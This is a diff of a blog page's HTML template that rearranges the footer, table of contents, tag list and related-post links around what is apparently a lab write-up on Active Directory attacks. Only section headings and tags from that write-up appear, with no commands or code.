-        
-
-      </footer>
     </div>
 
-    
+    <footer class="post-foot">
       
-      <button class="toc-btn" type="button" data-toc-open aria-expanded="false" aria-controls="toc" aria-label="On this page"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="M8 5h13" /><path d="M13 12h8" /><path d="M13 19h8" /><path d="M3 10a2 2 0 0 0 2 2h3" /><path d="M3 5v12a2 2 0 0 0 2 2h3" /></svg></button>
-      <div class="toc-backdrop" data-toc-close></div>
-      <div class="post-side" id="toc" data-toc-panel>
-        <nav class="toc-box" data-toc aria-label="On this page">
-          <div class="toc-head">
-            <p class="section-label"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="M8 5h13" /><path d="M13 12h8" /><path d="M13 19h8" /><path d="M3 10a2 2 0 0 0 2 2h3" /><path d="M3 5v12a2 2 0 0 0 2 2h3" /></svg> On this page</p>
-            <button class="icon-btn toc-x" type="button" data-toc-close aria-label="Close contents"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="M18 6 6 18" /><path d="m6 6 12 12" /></svg></button>
-          </div>
-          <div class="toc-scroll" data-toc-scroll>
-            <div class="toc-inner" data-toc-inner>
-              <div class="toc-track" aria-hidden="true"><span data-toc-bar></span></div>
-              <ol class="toc"><li class="toc-item toc-level-2"><a class="toc-link" href="#Recon"><span class="toc-text">Recon</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#nmap"><span class="toc-text">nmap</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#SMB"><span class="toc-text">SMB</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#BloodHound"><span class="toc-text">BloodHound</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#Port-80"><span class="toc-text">Port 80</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#WEB01"><span class="toc-text">WEB01</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#Strategy"><span class="toc-text">Strategy</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#ADIDNS"><span class="toc-text">ADIDNS</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#Shadow-Credentials"><span class="toc-text">Shadow Credentials</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#S4U2self"><span class="toc-text">S4U2self</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#Auth-as-pierre-durand"><span class="toc-text">Auth as pierre.durand</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#Enumeration"><span class="toc-text">Enumeration</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#Crack-Vault"><span class="toc-text">Crack Vault</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#Shell-as-Administrator-on-DC01"><span class="toc-text">Shell as Administrator on DC01</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#IT-Share"><span class="toc-text">IT Share</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#Golden-Ticket"><span class="toc-text">Golden Ticket</span></a></li></ol></li></ol>
-            </div>
-          </div>
+        <ul class="post-tags" aria-label="Tags"><li><a href="/tags/active-directory/">#active directory</a></li><li><a href="/tags/shadow-credentials/">#shadow credentials</a></li><li><a href="/tags/ntlm-relay/">#ntlm relay</a></li><li><a href="/tags/kenolab/">#kenolab</a></li><li><a href="/tags/adidns/">#adidns</a></li><li><a href="/tags/s4u2self/">#s4u2self</a></li><li><a href="/tags/ansible-vault/">#ansible vault</a></li><li><a href="/tags/golden-ticket/">#golden ticket</a></li></ul>
+      
+
+      
+        <nav class="adjacent" aria-label="More posts">
+          
+          <a href="/GameMaster-Kenolab/" rel="prev"><small>Older</small><span>GameMaster - Kenolab</span></a>
+          <a class="is-next" href="/HackTheBox-AD-Machines/" rel="next"><small>Newer</small><span>HackTheBox AD Machines</span></a>
         </nav>
-      </div>
-    
+      
+
+      
+        <section class="related">
+          <h2>Keep reading</h2>
+          <ul><li><a href="/ADCS-Attacks-with-Certipy/">ADCS Attacks with Certipy</a><time datetime="2024-06-26T15:42:13.000Z">Jun 2024</time></li><li><a href="/SugarCrash-Kenolab/">SugarCrash - Kenolab</a><time datetime="2026-12-19T21:01:24.000Z">Dec 2026</time></li><li><a href="/GameMaster-Kenolab/">GameMaster - Kenolab</a><time datetime="2026-11-18T22:46:44.000Z">Nov 2026</time></li></ul>
+        </section>
+      
+
+      
+
+    </footer>
   </div>
+
+  
+    
+    <button class="toc-btn" type="button" data-toc-open aria-expanded="false" aria-controls="toc" aria-label="Contents"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="M8 5h13" /><path d="M13 12h8" /><path d="M13 19h8" /><path d="M3 10a2 2 0 0 0 2 2h3" /><path d="M3 5v12a2 2 0 0 0 2 2h3" /></svg></button>
+    <div class="toc-backdrop" data-toc-close></div>
+    <div class="post-side" id="toc" data-toc-panel>
+      <nav class="toc-box" data-toc aria-label="Contents">
+        <div class="toc-head">
+          <p>Contents</p>
+          <button class="icon-btn toc-x" type="button" data-toc-close aria-label="Close contents"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="M18 6 6 18" /><path d="m6 6 12 12" /></svg></button>
+        </div>
+        <div class="toc-scroll" data-toc-scroll><ol class="toc"><li class="toc-item toc-level-2"><a class="toc-link" href="#Recon"><span class="toc-text">Recon</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#nmap"><span class="toc-text">nmap</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#SMB"><span class="toc-text">SMB</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#BloodHound"><span class="toc-text">BloodHound</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#Port-80"><span class="toc-text">Port 80</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#WEB01"><span class="toc-text">WEB01</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#Strategy"><span class="toc-text">Strategy</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#ADIDNS"><span class="toc-text">ADIDNS</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#Shadow-Credentials"><span class="toc-text">Shadow Credentials</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#S4U2self"><span class="toc-text">S4U2self</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#Auth-as-pierre-durand"><span class="toc-text">Auth as pierre.durand</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#Enumeration"><span class="toc-text">Enumeration</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#Crack-Vault"><span class="toc-text">Crack Vault</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#Shell-as-Administrator-on-DC01"><span class="toc-text">Shell as Administrator on DC01</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#IT-Share"><span class="toc-text">IT Share</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#Golden-Ticket"><span class="toc-text">Golden Ticket</span></a></li></ol></li></ol></div>
+      </nav>
+    </div>
+  
 </article>
 
   </main>
   
 <footer class="site-footer">
-  <div class="footer-inner">
-    <div class="footer-brand">
-      
-<svg class="wing-mark" viewBox="0 0 32 32" width="28" height="28" aria-hidden="true">
-  <defs>
-    <linearGradient id="wing-sheen-f" x1="0" y1="0" x2="1" y2="1">
-      <stop offset="0" stop-color="var(--sheen-a)"/>
-      <stop offset=".55" stop-color="var(--sheen-b)"/>
-      <stop offset="1" stop-color="var(--sheen-c)"/>
-    </linearGradient>
-  </defs>
-  <g fill="url(#wing-sheen-f)">
-    <path d="M15.2 14.6C12.4 6.8 6.4 2.9 3.4 4.6 0.6 6.2 2.2 12.6 8.6 14.9c2.1.8 4.3 1 6.6.9z"/>
-    <path d="M16.8 14.6c2.8-7.8 8.8-11.7 11.8-10 2.8 1.6 1.2 8-5.2 10.3-2.1.8-4.3 1-6.6.9z"/>
-    <path d="M15.2 17.2c-4.6-.4-8.6 1.2-9.6 4.4-.9 3 1.4 5.6 4.3 4.6 2.8-1 4.6-4.6 5.3-9z"/>
-    <path d="M16.8 17.2c4.6-.4 8.6 1.2 9.6 4.4.9 3-1.4 5.6-4.3 4.6-2.8-1-4.6-4.6-5.3-9z"/>
-  </g>
-  <rect x="15.35" y="10.5" width="1.3" height="15" rx=".65" fill="var(--ink)"/>
-</svg>
-
-      <p>&copy; 2023–2027 serioton</p>
-    </div>
-    <p class="footer-text">Posts are shared under <a target="_blank" href="https://creativecommons.org/licenses/by-nc-sa/4.0/" rel="license noopener noopener">CC BY-NC-SA 4.0</a></p>
+  <div class="wrap">
+    <p>&copy; 2023–2027 serioton</p>
+    
   </div>
 </footer>
-<button class="to-top" type="button" data-to-top aria-label="Back to top">
-  <svg class="to-top-ring" viewBox="0 0 40 40" aria-hidden="true"><circle cx="20" cy="20" r="18"/><circle class="to-top-fill" cx="20" cy="20" r="18" data-top-ring/></svg>
-  <svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="m5 12 7-7 7 7" /><path d="M12 19V5" /></svg>
-</button>
+<button class="to-top" type="button" data-to-top aria-label="Back to top"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="m5 12 7-7 7 7" /><path d="M12 19V5" /></svg></button>
 
   <div class="search" data-search hidden
      data-index="/search.json"
@@ -381,7 +555,7 @@
 </div>
 
   
-<script src="/js/morpho.js" defer></script>
+<script src="/js/sumi.js" defer></script>
 
 
 
